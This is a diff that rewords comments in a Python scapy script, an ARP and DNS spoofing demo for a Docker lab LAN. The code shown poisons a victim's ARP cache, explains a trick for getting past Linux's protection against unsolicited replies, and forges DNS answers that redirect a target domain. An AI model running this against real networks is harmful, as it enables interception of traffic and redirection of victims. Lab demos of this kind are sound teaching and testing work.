@@ -1,13 +1,9 @@
 #!/usr/bin/env python3
-"""
-ARP + DNS spoofing demo.
+"""ARP + DNS spoofing demo for a Docker LAN (victim / dns / attacker).
 
-Continuously poisons the victim's ARP cache so the DNS server's IP maps to
-the attacker's MAC. DNS queries from the victim therefore arrive at this
-container instead of the real resolver; we sniff them, forge replies that
-point the target domain at our own IP, and send them back.
-
-Designed for a 3-container Docker bridge LAN (victim / dns / attacker).
+We poison the victim's ARP cache so the DNS server's IP maps to our MAC.
+The victim's DNS queries then land here instead of the real resolver, and we
+answer them with our own IP.
 """
 
 import os
@@ -44,7 +40,7 @@ def log(msg: str) -> None:
 
 
 def resolve_mac(ip: str, retries: int = 20) -> str:
-    """ARP-request until we learn the MAC for `ip`."""
+    """Keep ARP-requesting until `ip` answers."""
     for attempt in range(1, retries + 1):
         ans, _ = srp(
             Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip),
@@ -60,13 +56,11 @@ def resolve_mac(ip: str, retries: int = 20) -> str:
 
 
 def poison_loop(victim_mac: str, attacker_mac: str) -> None:
-    """Tell the victim: '{DNS_IP} is at {attacker_mac}' on repeat.
+    """Repeatedly tell the victim that DNS_IP lives at our MAC.
 
-    We send TWO frames each cycle:
-      1. ARP REPLY (op=2) — the classic poison.
-      2. ARP REQUEST (op=1) sourced from DNS_IP — Linux learns sender
-         mappings from incoming requests too, and this bypasses the
-         locktime/REACHABLE protection that drops unsolicited replies.
+    Each cycle sends both an ARP reply (op=2) and a request (op=1) sourced
+    from DNS_IP. Linux also learns from the sender field of incoming requests,
+    which gets past the locktime that otherwise drops unsolicited replies.
     """
     fake_reply = Ether(src=attacker_mac, dst=victim_mac) / ARP(
         op=2,
@@ -87,12 +81,12 @@ def poison_loop(victim_mac: str, attacker_mac: str) -> None:
         sendp([fake_reply, fake_request], iface=IFACE, verbose=False)
         sent += 1
         if sent % 10 == 1:
-            log(f"poison heartbeat #{sent}: told {VICTIM_IP} that {DNS_IP} is at {attacker_mac}")
+            log(f"poisoned ARP #{sent}: {VICTIM_IP} now thinks {DNS_IP} is at {attacker_mac}")
         time.sleep(POISON_INTERVAL)
 
 
 def make_response(query, attacker_mac: str, victim_mac: str):
-    """Build a forged DNS A-record response pointing TARGET_DOMAIN at us."""
+    """Forge an A-record answer pointing the query at us."""
     qname = query[DNSQR].qname
     return (
         Ether(src=attacker_mac, dst=victim_mac)
@@ -114,7 +108,7 @@ def make_dns_handler(attacker_mac: str, victim_mac: str):
             return
         if pkt[IP].src != VICTIM_IP:
             return
-        if pkt[DNS].qr != 0:  # only intercept questions, not answers
+        if pkt[DNS].qr != 0:  # questions only, not answers
             return
         qname = pkt[DNSQR].qname.decode(errors="replace").rstrip(".")
         if not qname.endswith(TARGET_DOMAIN):
@@ -137,7 +131,7 @@ def main() -> int:
 
     log(f"resolving real DNS MAC ({DNS_IP}) ...")
     dns_mac = resolve_mac(DNS_IP)
-    log(f"  dns_mac={dns_mac}  (for reference — we will impersonate this on the victim)")
+    log(f"  dns_mac={dns_mac}  (the MAC we'll impersonate)")
 
     threading.Thread(
         target=poison_loop, args=(victim_mac, attacker_mac), daemon=True
@@ -146,9 +140,8 @@ def main() -> int:
 
     handler = make_dns_handler(attacker_mac, victim_mac)
     log("Sniffing for DNS queries from the victim ... (Ctrl-C to stop)")
-    # No BPF filter: Alpine's libpcap symlinks aren't exposed to scapy's
-    # ctypes loader, and we'd just see "Cannot set filter" noise. Python-side
-    # filtering inside the handler is plenty fast for a demo.
+    # No BPF filter: scapy can't load Alpine's libpcap to set one, so we
+    # filter in the handler instead. Fine for a demo's traffic volume.
     try:
         sniff(iface=IFACE, prn=handler, store=False)
     except KeyboardInterrupt:
